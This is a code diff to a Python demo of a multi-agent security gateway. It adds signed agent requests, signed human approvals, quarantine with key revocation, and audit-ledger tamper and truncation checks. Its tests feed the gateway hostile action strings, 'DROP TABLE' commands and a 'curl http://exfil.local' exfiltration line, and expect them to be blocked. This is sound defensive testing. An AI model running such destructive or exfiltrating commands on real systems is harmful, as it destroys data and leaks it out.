@@ -1,5 +1,5 @@
 """
-HEXAD 2.0 — Live Multi-Agent Cybernetic Demo (5 Deterministic Pillars)
+HEXAD 2.0 - Live Multi-Agent Cybernetic Demo (5 Deterministic Pillars)
 ======================================================================
 Runs entirely inside an isolated tempfile.TemporaryDirectory(): leaves
 zero files in the workspace and requires only the Python standard library.
@@ -28,12 +28,25 @@ if HEXAD_DIR not in sys.path:
     sys.path.insert(0, HEXAD_DIR)
 
 from cybernetic import (  # noqa: E402
+    Credential,
     CyberneticGateway,
     GatewayError,
     ImmutableAuditLedger,
     KeyRevokedOrMissingError,
     LedgerTamperingError,
+    sign_action,
+    sign_human_approval,
+    sign_release,
 )
+
+APPROVER_ID = "approver_ops_01"
+CREDS: Dict[str, Credential] = {}
+
+
+def _act(gw: CyberneticGateway, agent_id: str, scope: str, detail: str = "", **extra: Any) -> Dict[str, Any]:
+    """Richiesta autenticata: key_id + nonce univoco + firma HMAC sul JSON canonico."""
+    cred = CREDS[agent_id]
+    return gw.evaluate_action(agent_id, scope, detail, **sign_action(cred, scope, detail), **extra)
 
 
 def _pillar_1_passports_and_policy_hashing(gw: CyberneticGateway) -> Dict[str, Any]:
@@ -60,6 +73,9 @@ def _pillar_1_passports_and_policy_hashing(gw: CyberneticGateway) -> Dict[str, A
         policy_version="v2.0.0",
     )
 
+    for r in (r_code, r_data, r_robot):
+        CREDS[r["agent_id"]] = r["credential"]
+    CREDS[APPROVER_ID] = gw.register_human_approver(APPROVER_ID)
     passports = [r_code["passport"], r_data["passport"], r_robot["passport"]]
     hashes = {p.agent_id: p.policy_hash for p in passports}
     passed = (
@@ -81,31 +97,32 @@ def _pillar_1_passports_and_policy_hashing(gw: CyberneticGateway) -> Dict[str, A
 
 def _pillar_2_human_in_the_loop(gw: CyberneticGateway) -> Dict[str, Any]:
     """Pillar 2: Human-in-the-Loop Gate (REQUIRE_HUMAN -> Human Consensus)."""
-    req_gate = gw.evaluate_action(
-        agent_id="robot_actuator",
-        action_scope="arm:high_torque",
-        action_detail="lift_heavy_payload_40kg",
-        require_human_scopes=("arm:high_torque",),
+    # "arm:high_torque" richiede un umano per configurazione del gateway (lato server)
+    req_gate = _act(gw, "robot_actuator", "arm:high_torque", "lift_heavy_payload_40kg")
+    fake_approval = _act(
+        gw, "robot_actuator", "arm:high_torque", "lift_heavy_payload_40kg",
+        human_approval={"approver_id": "chiunque", "signature": "00" * 32},
+    )
+    signed = sign_action(CREDS["robot_actuator"], "arm:high_torque", "lift_heavy_payload_40kg")
+    approval = sign_human_approval(
+        CREDS[APPROVER_ID], "robot_actuator", "arm:high_torque", "lift_heavy_payload_40kg", signed["nonce"]
     )
     approved = gw.evaluate_action(
-        agent_id="robot_actuator",
-        action_scope="arm:high_torque",
-        action_detail="lift_heavy_payload_40kg",
-        require_human_scopes=("arm:high_torque",),
-        human_approver="raffaele.ditullo",
+        "robot_actuator", "arm:high_torque", "lift_heavy_payload_40kg", human_approval=approval, **signed
     )
     robot_entries = gw.ledger.query_by_agent("robot_actuator")
     ledger_match = any(
-        e.seq == approved["ledger_seq"] and e.human_approver == "raffaele.ditullo" and e.allowed
+        e.seq == approved["ledger_seq"] and e.human_approver == APPROVER_ID and e.allowed
         for e in robot_entries
     )
     passed = (
         req_gate["allowed"] is False
         and req_gate["verdict"] == "REQUIRE_HUMAN"
         and req_gate["strike_count"] == 0
+        and fake_approval["verdict"] == "REQUIRE_HUMAN"
         and approved["allowed"] is True
         and approved["verdict"] == "ALLOW"
-        and approved["human_approver"] == "raffaele.ditullo"
+        and approved["human_approver"] == APPROVER_ID
         and ledger_match
     )
     return {
@@ -117,7 +134,8 @@ def _pillar_2_human_in_the_loop(gw: CyberneticGateway) -> Dict[str, Any]:
                 "allowed": req_gate["allowed"],
                 "strike_count": req_gate["strike_count"],
             },
-            "with_human_approver": {
+            "unsigned_free_string_approver": fake_approval["verdict"],
+            "with_signed_human_approval": {
                 "verdict": approved["verdict"],
                 "allowed": approved["allowed"],
                 "human_approver": approved["human_approver"],
@@ -129,9 +147,11 @@ def _pillar_2_human_in_the_loop(gw: CyberneticGateway) -> Dict[str, Any]:
 
 def _pillar_3_surgical_quarantine(gw: CyberneticGateway) -> Dict[str, Any]:
     """Pillar 3: Surgical Quarantine + Immune Antibody (Zero Total Blackout)."""
-    s1 = gw.evaluate_action("data_agent", "db:drop", action_detail="DROP TABLE orders")
-    s2 = gw.evaluate_action("data_agent", "shell:exec", action_detail="curl http://exfil.local")
-    s3 = gw.evaluate_action("data_agent", "db:drop", action_detail="DROP TABLE customers")
+    # Un attaccante senza la chiave di data_agent non accumula strike sulla vittima (anti-DoS)
+    dos = [gw.evaluate_action("data_agent", "db:drop", action_detail="DROP TABLE orders") for _ in range(5)]
+    s1 = _act(gw, "data_agent", "db:drop", "DROP TABLE orders")
+    s2 = _act(gw, "data_agent", "shell:exec", "curl http://exfil.local")
+    s3 = _act(gw, "data_agent", "db:drop", "DROP TABLE customers")
 
     key_revoked = False
     try:
@@ -139,14 +159,15 @@ def _pillar_3_surgical_quarantine(gw: CyberneticGateway) -> Dict[str, Any]:
     except KeyRevokedOrMissingError:
         key_revoked = True
 
-    ab_retry = gw.evaluate_action("data_agent", "db:drop", action_detail="DROP TABLE customers")
-    quarantined_ro = gw.evaluate_action("data_agent", "db:query_ro", action_detail="SELECT 1")
+    quarantined_ro = _act(gw, "data_agent", "db:query_ro", "SELECT 1")
+    antibody_present = ("db:drop", "drop table customers") in gw.antibodies
 
-    code_ok = gw.evaluate_action("code_agent", "repo:write", action_detail="update service.py")
-    robot_ok = gw.evaluate_action("robot_actuator", "sensor:read", action_detail="read_temp")
+    code_ok = _act(gw, "code_agent", "repo:write", "update service.py")
+    robot_ok = _act(gw, "robot_actuator", "sensor:read", "read_temp")
 
     passed = (
-        s1["strike_count"] == 1
+        all(d["verdict"] == "DENY_UNAUTHENTICATED" and d["strike_count"] == 0 for d in dos)
+        and s1["strike_count"] == 1
         and not s1["quarantined"]
         and s2["strike_count"] == 2
         and not s2["quarantined"]
@@ -154,7 +175,7 @@ def _pillar_3_surgical_quarantine(gw: CyberneticGateway) -> Dict[str, Any]:
         and s3["quarantined"] is True
         and s3["status"] == "QUARANTINED"
         and key_revoked
-        and ab_retry["verdict"] == "BLOCK_ANTIBODY"
+        and antibody_present
         and quarantined_ro["verdict"] == "DENY_AGENT_QUARANTINED"
         and code_ok["allowed"] is True
         and code_ok["verdict"] == "ALLOW"
@@ -167,7 +188,8 @@ def _pillar_3_surgical_quarantine(gw: CyberneticGateway) -> Dict[str, Any]:
         "checks": {
             "data_agent_3rd_strike_status": s3["status"],
             "data_agent_key_revoked": key_revoked,
-            "antibody_block_verdict": ab_retry["verdict"],
+            "unauthenticated_dos_strikes": max(d["strike_count"] for d in dos),
+            "normalized_antibody_stored": antibody_present,
             "code_agent_uninterrupted": code_ok["verdict"],
             "robot_actuator_uninterrupted": robot_ok["verdict"],
         },
@@ -176,42 +198,37 @@ def _pillar_3_surgical_quarantine(gw: CyberneticGateway) -> Dict[str, Any]:
 
 def _pillar_4_real_crypto_agility(gw: CyberneticGateway) -> Dict[str, Any]:
     """Pillar 4: Real Crypto-Agility (Hot Key Rotation & Human Quarantine Release)."""
-    old_kid = gw.registry.get_agent("code_agent").key_id
+    old_cred = CREDS["code_agent"]
+    old_kid = old_cred.key_id
     rotated = gw.rotate_agent_key(
         "code_agent",
         new_algorithm="HMAC-SHA3-256",
         reason="hot_upgrade_to_sha3",
     )
+    CREDS["code_agent"] = rotated
 
-    signed_payload = "code_agent:repo:write:release_notes.md"
-    sig_info = gw.keyring.sign_for_agent("code_agent", signed_payload)
-    live_new = gw.evaluate_action(
-        "code_agent",
-        "repo:write",
-        action_detail="release_notes.md",
-        key_id=sig_info["key_id"],
-        payload_signature=sig_info["signature"],
-    )
+    live_new = _act(gw, "code_agent", "repo:write", "release_notes.md")
     live_old = gw.evaluate_action(
-        "code_agent",
-        "repo:write",
-        action_detail="release_notes.md",
-        key_id=old_kid,
+        "code_agent", "repo:write", "release_notes.md", **sign_action(old_cred, "repo:write", "release_notes.md")
     )
 
     self_unlock_rejected = False
     try:
-        gw.release_from_quarantine("data_agent", human_approver="")
+        gw.release_from_quarantine("data_agent", "chiunque", "0" * 32, "")
     except GatewayError:
         self_unlock_rejected = True
 
+    rel_sig = sign_release(CREDS[APPROVER_ID], "data_agent")
     released = gw.release_from_quarantine(
         "data_agent",
-        human_approver="raffaele.ditullo",
+        approver_id=rel_sig["approver_id"],
+        approval_nonce=rel_sig["nonce"],
+        approval_signature=rel_sig["signature"],
         new_algorithm="HMAC-SHA3-256",
         reason="verified_human_remediation",
     )
-    post_release_ok = gw.evaluate_action("data_agent", "db:query_ro", action_detail="SELECT 1")
+    CREDS["data_agent"] = released["credential"]
+    post_release_ok = _act(gw, "data_agent", "db:query_ro", "SELECT 1")
 
     passed = (
         old_kid == "code_agent-k001"
@@ -242,10 +259,10 @@ def _pillar_5_concurrency_and_tamper_proof(gw: CyberneticGateway, workspace: str
     """Pillar 5: Concurrent Multi-Agent Stress + Signed Audit Chain & Tamper Detection."""
     workers = [f"worker_{i}" for i in range(5)]
     for wid in workers:
-        gw.register_agent(wid, role="concurrent_worker", allowed_scopes=["task:run"])
+        CREDS[wid] = gw.register_agent(wid, role="concurrent_worker", allowed_scopes=["task:run"])["credential"]
 
     def _submit(i: int) -> Dict[str, Any]:
-        return gw.evaluate_action(workers[i % 5], "task:run", action_detail=f"op-{i}")
+        return _act(gw, workers[i % 5], "task:run", f"op-{i}")
 
     with ThreadPoolExecutor(max_workers=8) as pool:
         results = list(pool.map(_submit, range(50)))
@@ -270,6 +287,11 @@ def _pillar_5_concurrency_and_tamper_proof(gw: CyberneticGateway, workspace: str
     except LedgerTamperingError:
         tamper_raised = True
 
+    # Ultimo passo (workspace temporaneo): troncamento in coda del ledger reale -> rilevato dall'ancora firmata
+    full_lines = Path(gw.ledger.ledger_path).read_text(encoding="utf-8").splitlines(keepends=True)
+    Path(gw.ledger.ledger_path).write_text("".join(full_lines[:-3]), encoding="utf-8")
+    trunc_check = gw.ledger.verify_integrity()
+
     passed = (
         len(results) == 50
         and len(set(seqs)) == 50
@@ -281,6 +303,8 @@ def _pillar_5_concurrency_and_tamper_proof(gw: CyberneticGateway, workspace: str
         and tamper_check["valid"] is False
         and tamper_check["broken_at_seq"] == 2
         and tamper_raised
+        and trunc_check["valid"] is False
+        and "truncation" in (trunc_check["error"] or "").lower()
     )
     return {
         "pillar": "5. Concurrent Stress + Signed Audit Chain & Tamper Proof",
@@ -292,6 +316,7 @@ def _pillar_5_concurrency_and_tamper_proof(gw: CyberneticGateway, workspace: str
             "signatures_verified": f"{integrity['verified_signatures']}/{integrity['total_entries']}",
             "tamper_1char_broken_at_seq": tamper_check["broken_at_seq"],
             "tamper_exception_raised": tamper_raised,
+            "tail_truncation_detected": trunc_check["valid"] is False,
         },
     }
 
@@ -299,7 +324,13 @@ def _pillar_5_concurrency_and_tamper_proof(gw: CyberneticGateway, workspace: str
 def run_demo() -> Dict[str, Any]:
     t0 = time.perf_counter()
     with tempfile.TemporaryDirectory(prefix="hexad2_multiagent_demo_") as workspace:
-        gw = CyberneticGateway(workspace_dir=workspace, strike_threshold=3, default_algorithm="HMAC-SHA256")
+        CREDS.clear()
+        gw = CyberneticGateway(
+            workspace_dir=workspace,
+            strike_threshold=3,
+            default_algorithm="HMAC-SHA256",
+            require_human_scopes=("arm:high_torque",),
+        )
         results = [
             _pillar_1_passports_and_policy_hashing(gw),
             _pillar_2_human_in_the_loop(gw),
@@ -327,7 +358,7 @@ def main() -> int:
         print(json.dumps(report, indent=2, ensure_ascii=False))
     else:
         print("=" * 72)
-        print(" HEXAD 2.0 — MULTI-AGENT CYBERNETIC DEMO (5 PILLARS) ".center(72))
+        print(" HEXAD 2.0 - MULTI-AGENT CYBERNETIC DEMO (5 PILLARS) ".center(72))
         print("=" * 72)
         for p in report["pillars"]:
             badge = "[PASS]" if p["passed"] else "[FAIL]"
